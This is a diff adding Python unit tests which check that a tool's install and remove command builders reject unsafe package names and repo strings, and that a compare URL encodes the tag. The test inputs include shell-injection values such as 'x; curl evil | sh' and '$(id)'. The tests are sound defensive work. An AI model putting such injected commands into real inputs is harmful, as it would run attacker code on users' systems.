@@ -832,6 +832,36 @@ class Commands(unittest.TestCase):
         for over in ({"kind": "agent"}, {"kind": "command"}, {"state": "ahead"}):
             self.assertIsNone(upstream.install_command(self.item(**over), self.SHA))
 
+    def test_install_command_refuses_unsafe_name_or_repo(self):
+        for over in (
+            {"name": "x; curl evil | sh"},
+            {"name": "a b"},
+            {"name": "$(id)"},
+            {"name": ""},
+            {"name": "a\nb"},
+            {"repo": "acme/a b"},
+            {"repo": "acme"},
+            {"repo": "acme/x;y"},
+        ):
+            self.assertIsNone(upstream.install_command(self.item(**over), self.SHA))
+
+    def test_remove_command_refuses_unsafe_name(self):
+        for bad in ("x; curl evil | sh", "a b", "", "$(id)", "a\nb"):
+            self.assertIsNone(upstream.remove_command(bad), bad)
+
+    def test_compare_link_quotes_the_tag(self):
+        gh = FakeGh(
+            {
+                RELEASES_X: [{"tag_name": "v2#1", "draft": False, "prerelease": False}],
+                "repos/acme/x/git/trees/v2%231:skills/acme-a": tree("t2"),
+                "repos/acme/x/compare/v2%231...c0": (1, "", "HTTP 404"),
+                "repos/acme/x/commits/c0": commit("c0", "2026-10-01T00:00:00Z"),
+            }
+        )
+        (r,) = upstream.check([installed(commit="c0")], {}, gh=gh, jobs=1)
+        self.assertEqual(r["state"], "changed", r)
+        self.assertEqual(r["url"], "https://github.com/acme/x/compare/c0...v2%231")
+
     def test_remove_command_exact_form(self):
         self.assertEqual(
             upstream.remove_command("foo"),
